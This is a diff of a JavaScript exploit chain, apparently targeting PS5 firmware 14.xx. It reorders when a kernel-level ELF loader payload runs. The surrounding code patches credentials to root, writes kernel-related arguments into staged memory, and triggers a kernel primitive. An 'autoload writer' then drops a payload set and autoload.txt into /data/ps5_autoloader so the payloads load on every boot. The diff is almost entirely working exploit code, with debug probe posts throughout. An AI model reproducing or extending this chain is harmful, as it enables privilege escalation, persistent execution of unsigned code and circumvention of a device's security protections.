@@ -6489,36 +6489,19 @@ if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage
 probePost('p12esc2-smoke-pre', `stub=0x${(p12JxRxNum + 0x100).toString(16)}|k1=${k1Count}`);
 triggerK1(stage.backing + 0x1D400, p12JxRxNum + 0x100);
 probePost('p12esc2-smoke-ret', `k1=${k1Count}`);
-if (p12ElfEntryNum && p12OvrOk && p12SdkTestOk && p12RunPayload) {
- stage_view.setUint32(0x1D500, p12LdPipeRfd, true); stage_view.setUint32(0x1D504, p12LdPipeWfd, true);
- stage_view.setUint32(0x1D510, p12LdMaster, true); stage_view.setUint32(0x1D514, p12LdVictim, true);
- stage_view.setUint32(0x1D520, 0, true);
- stage_write64(stage_view, 0x1D400 + 0x00, p12GetpidAddr);
- stage_write64(stage_view, 0x1D400 + 0x08, BigInt(stage.backing + 0x1D500));
- stage_write64(stage_view, 0x1D400 + 0x10, BigInt(stage.backing + 0x1D510));
- stage_write64(stage_view, 0x1D400 + 0x18, p12KpPipeObj);
- stage_write64(stage_view, 0x1D400 + 0x20, p12KdataBase);
- stage_write64(stage_view, 0x1D400 + 0x28, BigInt(stage.backing + 0x1D520));
- probePost('p12esc2-elx-pre', `entry=0x${p12ElfEntryNum.toString(16)}|args=0x${(stage.backing + 0x1D400).toString(16)}|getpid=0x${p12GetpidAddr.toString(16)}|kpipe=0x${p12KpPipeObj.toString(16)}|kdata=0x${p12KdataBase.toString(16)}|ovr=${p12OvrOk}|rwpipe=${p12LdPipeRfd},${p12LdPipeWfd}|rwpair=${p12LdMaster},${p12LdVictim}|k1=${k1Count}`);
- triggerK1(stage.backing + 0x1D400, p12ElfEntryNum);
- p12PayloadOut = stage_view.getInt32(0x1D520, true);
- probePost('p12esc2-elx-ret', `out=${p12PayloadOut}|entry=0x${p12ElfEntryNum.toString(16)}|k1=${k1Count}`);
-} else {
- probePost('p12esc2-elx-skip', `entry=0x${p12ElfEntryNum.toString(16)}|ovr=${p12OvrOk}|sdk=${p12SdkTestOk}|k1=${k1Count}`);
-}
  // ---- 14.xx autoload writer (13.60 kexp.js parity) -------------------------
- // Runs here, in-chain, while the p12 syscall frames and the ucred-patched
- // root context are still live (same p12_frame + triggerK1 pattern the fs
- // probe above uses). Writes the 14.xx payload set + autoload.txt to
+ // Runs here, BEFORE the elfldr entry call, while the p12 syscall frames
+ // and ucred-patched root context are mid-rhythm (same p12_frame + triggerK1
+ // pattern as the walk/smoke syscalls just above). Writes the 14.xx payload set + autoload.txt to
  // /data/ps5_autoloader; the unified autoloader in the tile reads them on
  // every boot. (The post-verdict JS userland path crashed the renderer, so
  // the writes happen before the verdict instead.)
  (() => {
    try {
      const AW_DIR = '/data/ps5_autoloader';
-     const AW_CHUNK = 0x3000;
-     const AW_BUF = 0x10000;  // staged dirent scratch, free after the fs probe
-     const AW_PATH = 0x13f00; // path string scratch used by p12fsSetPath above
+     const AW_CHUNK = 0x2800;
+     const AW_BUF = 0x14400;  // free stage gap 0x14400..0x16bff (see offset map)
+     const AW_PATH = 0x16e00; // free stage gap tail (paths < 512 B)
      const hex = (v) => '0x' + (v >>> 0).toString(16);
      const awSys = (sysno, a0, a1, a2) => {
        p12_frame(sysno, a0, a1 === undefined ? 0 : a1, a2 === undefined ? 0 : a2, 0, 0, 0);
@@ -6603,6 +6586,23 @@ if (p12ElfEntryNum && p12OvrOk && p12SdkTestOk && p12RunPayload) {
    }
  })();
 
+if (p12ElfEntryNum && p12OvrOk && p12SdkTestOk && p12RunPayload) {
+ stage_view.setUint32(0x1D500, p12LdPipeRfd, true); stage_view.setUint32(0x1D504, p12LdPipeWfd, true);
+ stage_view.setUint32(0x1D510, p12LdMaster, true); stage_view.setUint32(0x1D514, p12LdVictim, true);
+ stage_view.setUint32(0x1D520, 0, true);
+ stage_write64(stage_view, 0x1D400 + 0x00, p12GetpidAddr);
+ stage_write64(stage_view, 0x1D400 + 0x08, BigInt(stage.backing + 0x1D500));
+ stage_write64(stage_view, 0x1D400 + 0x10, BigInt(stage.backing + 0x1D510));
+ stage_write64(stage_view, 0x1D400 + 0x18, p12KpPipeObj);
+ stage_write64(stage_view, 0x1D400 + 0x20, p12KdataBase);
+ stage_write64(stage_view, 0x1D400 + 0x28, BigInt(stage.backing + 0x1D520));
+ probePost('p12esc2-elx-pre', `entry=0x${p12ElfEntryNum.toString(16)}|args=0x${(stage.backing + 0x1D400).toString(16)}|getpid=0x${p12GetpidAddr.toString(16)}|kpipe=0x${p12KpPipeObj.toString(16)}|kdata=0x${p12KdataBase.toString(16)}|ovr=${p12OvrOk}|rwpipe=${p12LdPipeRfd},${p12LdPipeWfd}|rwpair=${p12LdMaster},${p12LdVictim}|k1=${k1Count}`);
+ triggerK1(stage.backing + 0x1D400, p12ElfEntryNum);
+ p12PayloadOut = stage_view.getInt32(0x1D520, true);
+ probePost('p12esc2-elx-ret', `out=${p12PayloadOut}|entry=0x${p12ElfEntryNum.toString(16)}|k1=${k1Count}`);
+} else {
+ probePost('p12esc2-elx-skip', `entry=0x${p12ElfEntryNum.toString(16)}|ovr=${p12OvrOk}|sdk=${p12SdkTestOk}|k1=${k1Count}`);
+}
 function p12DynScan(base, size) {
   if (base <= 0x10000n || size <= 0n) return '|empty';
   const cap = size > 0x40000n ? 0x40000n : size;
